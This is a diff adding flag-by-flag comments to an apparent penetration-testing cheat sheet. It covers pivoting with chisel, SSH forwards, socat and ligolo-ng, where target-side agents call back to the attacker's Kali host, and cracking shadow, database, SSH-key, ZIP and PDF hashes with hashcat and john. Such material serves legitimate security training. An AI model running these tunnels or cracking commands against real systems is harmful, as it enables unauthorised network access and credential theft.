@@ -1348,15 +1348,21 @@ Use these tools to forward local ports or reach internal subnets not directly re
 ```bash
 # 1. On your Kali machine (start the Chisel server listening):
 #> Open the server side of the tunnel: the client on the target will connect here, crossing outbound firewalls
+#- chisel server : starts the server side of the tunnel
+#- -p 8000 : port the server listens on
+#- --reverse : lets clients request reverse port forwards/socks (required for outbound pivoting)
 chisel server -p 8000 --reverse
 
 # 2. On the target (connect to the Kali server):
 # Option A: Reverse port forward of a single local port (e.g. port 9229 or 8080):
 #> Forwards a single internal target port all the way to you: useful to reach a specific service (e.g. a debugger)
+#- chisel client $TUN0:8000 : connects to the Chisel server on your Kali box
+#- R:9229:127.0.0.1:9229 : reverse forward — port 9229 on Kali → the target's local 9229
 ./chisel client $TUN0:8000 R:9229:127.0.0.1:9229
 
 # Option B: Full SOCKS5 proxy to reach the whole internal network:
 #> Sets up a full SOCKS5 proxy: with proxychains you freely browse the whole internal subnet behind the target
+#- R:socks : opens a reverse SOCKS5 proxy on Kali (default port 1080) that exits through the target's network
 ./chisel client $TUN0:8000 R:socks
 # Then on Kali use: proxychains <command> (configuring 'socks5 127.0.0.1 1080' in /etc/proxychains4.conf)
 ```
@@ -1365,14 +1371,20 @@ chisel server -p 8000 --reverse
 ```bash
 # --- Local Port Forwarding (remote port brought to local Kali) ---
 #> If you already have SSH access to the target, forward one of its internal ports to you with no extra tools
+#- -L 8080:127.0.0.1:8080 : local (Kali) port 8080 forwards to 8080 as seen from the target
+#- -N : no remote command (tunnel only); -f sends ssh to the background
 ssh -L 8080:127.0.0.1:8080 $USER@$IP -N -f
 
 # --- Dynamic SOCKS Proxy (full SOCKS tunnel via SSH) ---
 #> A single SSH tunnel becomes a SOCKS proxy to the whole network reachable from the target: zero extra tools on the target
+#- -D 1080 : opens a dynamic SOCKS proxy on local port 1080
+#- -N -f : no remote command, in the background
 ssh -D 1080 $USER@$IP -N -f                             # Use it with proxychains!
 
 # --- Remote Port Forwarding (Kali port exposed to the target) ---
 #> Exposes one of your services (e.g. a listener) to the target: useful when the target needs to reach you
+#- -R 4444:127.0.0.1:4444 : port 4444 on the remote side forwards to local (Kali) 4444
+#- -N -f : no remote command, in the background
 ssh -R 4444:127.0.0.1:4444 attacker@$TUN0 -N -f
 ```
 
@@ -1380,6 +1392,9 @@ ssh -R 4444:127.0.0.1:4444 attacker@$TUN0 -N -f
 ```bash
 # Redirect traffic from port 8080 on the target to port 80 on the Kali machine:
 #> Lightweight alternative when chisel/ligolo aren't available: socat does pure redirection, no encrypted tunnel
+#- TCP-LISTEN:8080 : listens on port 8080 of the target
+#- fork : handles multiple connections in parallel (a new instance per client)
+#- TCP:$TUN0:80 : forwards each connection to port 80 on Kali
 socat TCP-LISTEN:8080,fork TCP:$TUN0:80 &
 ```
 
@@ -1388,12 +1403,18 @@ Ligolo-ng creates a TUN network interface on Kali, letting you reach the target'
 ```bash
 # 1. On your Kali machine: set up the TUN interface and start the proxy
 #> Create a real network interface: no proxychains, route traffic as if it were a VPN into the internal network
+#- ip tuntap add ... mode tun ligolo : creates the TUN interface named "ligolo"
+#- ip link set ligolo up : brings the interface up
+#- ligolo-proxy -selfcert : starts the proxy with a self-signed TLS certificate
+#- -laddr 0.0.0.0:11601 : address and port the proxy waits for agents on
 sudo ip tuntap add user $(whoami) mode tun ligolo
 sudo ip link set ligolo up
 ./ligolo-proxy -selfcert -laddr 0.0.0.0:11601
 
 # 2. On the target: connect the Agent to Kali
 #> The agent on the target opens the tunnel to your proxy: from here on, the internal network is reachable from Kali
+#- -connect $TUN0:11601 : connects to the Ligolo proxy on your Kali box
+#- -ignore-cert : skips verification of the proxy's self-signed certificate
 ./ligolo-agent -connect $TUN0:11601 -ignore-cert
 
 # 3. In the ligolo-proxy console on Kali: select the session and add a route:
@@ -1411,23 +1432,31 @@ sudo ip link set ligolo up
 # --- CRACKING LINUX SHADOW HASHES ---
 # SHA-512 crypt ($6$):
 #> The most common format in /etc/shadow on modern distros: -r applies mutations to increase the odds of success
+#- -m 1800 : sha512crypt hash mode ($6$)
+#- hashes.txt : file with the hashes to crack; then the wordlist
+#- -r <rule> : applies a mutation-rules file to the words
+#- -O : optimized kernel (faster, caps the maximum password length)
 hashcat -m 1800 hashes.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt -r /usr/share/hashcat/rules/best66.rule -O
 
 # MD5 crypt ($1$):
 #> Older format ($1$), still found on old systems: much faster to crack than SHA-512
+#- -m 500 : md5crypt hash mode ($1$)
 hashcat -m 500 hashes.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt -O
 
 # Yescrypt ($y$):
 #> The newer format on updated distros (Debian 12+, Ubuntu 22.04+): recognize it by the $y$ prefix
+#- -m 32000 : yescrypt hash mode ($y$)
 hashcat -m 32000 hashes.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt
 
 # --- CRACKING DATABASE HASHES ---
 # MySQL 4.1+:
 #> Credential dump from a MySQL database: this is the hash format used by the password column
+#- -m 300 : MySQL 4.1+ hash mode (double SHA1)
 hashcat -m 300 hashes.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt
 
 # Generic SHA-1 (with best66 mutations):
 #> Plain SHA-1 is very fast to crack: use it when the found hash has no more specific recognizable format
+#- -m 100 : generic SHA1 hash mode
 hashcat -m 100 hashes.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt -r /usr/share/hashcat/rules/best66.rule -O
 ```
 
@@ -1435,12 +1464,17 @@ hashcat -m 100 hashes.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou
 ```bash
 # --- CRACKING A PASSPHRASE-PROTECTED SSH PRIVATE KEY ---
 #> A found SSH key protected by a passphrase is useless until you crack it: john tries the wordlist
+#- ssh2john id_rsa : converts the private key into a john-crackable hash
+#- john --wordlist=<file> : tries the wordlist words against the hash
+#- john --show : shows the already-cracked passwords (read from the pot file)
 ssh2john id_rsa > id_rsa.hash
 john --wordlist=/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt id_rsa.hash
 john --show id_rsa.hash
 
 # --- CRACKING ZIP ARCHIVES AND PDF FILES ---
 #> Same principle on password-protected files: extract the hash with the dedicated *2john script and crack it with john
+#- zip2john / pdf2john : extract the password hash from the archive/PDF
+#- john --wordlist=<file> : cracks the extracted hash with the wordlist
 zip2john file.zip > zip.hash && john --wordlist=/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt zip.hash
 pdf2john file.pdf > pdf.hash && john --wordlist=/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt pdf.hash
 ```
